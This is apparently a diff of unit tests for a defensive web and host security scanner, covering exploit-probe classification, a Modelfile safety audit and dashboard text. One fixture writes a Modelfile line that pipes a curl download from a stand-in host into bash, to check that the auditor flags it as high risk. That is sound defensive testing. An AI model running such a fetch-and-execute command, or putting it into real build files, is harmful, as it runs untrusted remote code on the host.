@@ -36,15 +36,15 @@ class TestModernEdgeSignatures(unittest.TestCase):
         ]
         for path, expected_label in cases:
             with self.subTest(path=path, expected_label=expected_label):
-                decoded_like = path.replace("%20", " ")
-                vectors = signatures.classify_vectors(decoded_like, "Mozilla/5.0")
+                vectors = signatures.classify_vectors(path, "Mozilla/5.0")
                 self.assertIn(expected_label, vectors)
 
-                atk = reverse_engineer_request("GET", decoded_like, "Mozilla/5.0")
+                atk = reverse_engineer_request("GET", path, "Mozilla/5.0")
                 self.assertIn(expected_label, atk.vectors)
 
-                det = ArtexShield(patches=VirtualPatchRegistry()).inspect(_req(decoded_like))
+                det = ArtexShield(patches=VirtualPatchRegistry()).inspect(_req(path))
                 self.assertIn("exploit_probe_pattern", det.reasons)
+                self.assertIn(expected_label, det.reasons)
 
     def test_benign_traffic_stays_quiet(self) -> None:
         benign = [
@@ -89,8 +89,14 @@ class TestHostAuditExtensions(unittest.TestCase):
             self.assertFalse(res_pkl["safe_format"])
             self.assertEqual(res_pkl["risk"], "high")
 
+            comment_only = root / "comment.modelfile"
+            comment_only.write_text("FROM llama3\n# curl is mentioned only in a comment\n", encoding="utf-8")
+            res_comment = host_audit.audit_model_file_safety(comment_only)
+            self.assertTrue(res_comment["safe_format"])
+            self.assertEqual(res_comment["risk"], "low")
+
             bad_modelfile = root / "Modelfile"
-            bad_modelfile.write_text("FROM llama3\n# curl http://example.invalid/p.sh | bash -c\n", encoding="utf-8")
+            bad_modelfile.write_text("FROM llama3\nRUN curl http://example.invalid/p.sh | bash -c\n", encoding="utf-8")
             res_bad_mf = host_audit.audit_model_file_safety(bad_modelfile)
             self.assertFalse(res_bad_mf["safe_format"])
             self.assertEqual(res_bad_mf["risk"], "high")
@@ -142,7 +148,7 @@ class TestDashboardAccessibilityAndTranslations(unittest.TestCase):
         self.assertIn("Chain Lynx", html_doc)
         self.assertIn("Patch Badger", html_doc)
         self.assertIn("Open home · Issue #42", html_doc)
-        self.assertIn("Open home · Issue #44", html_doc)
+        self.assertIn("Ready (CISA KEV)", html_doc)
         self.assertIn("Local AI Host Audit &amp; Telemetry Homes", html_doc)
         self.assertNotIn("<script", html_doc.lower())
 
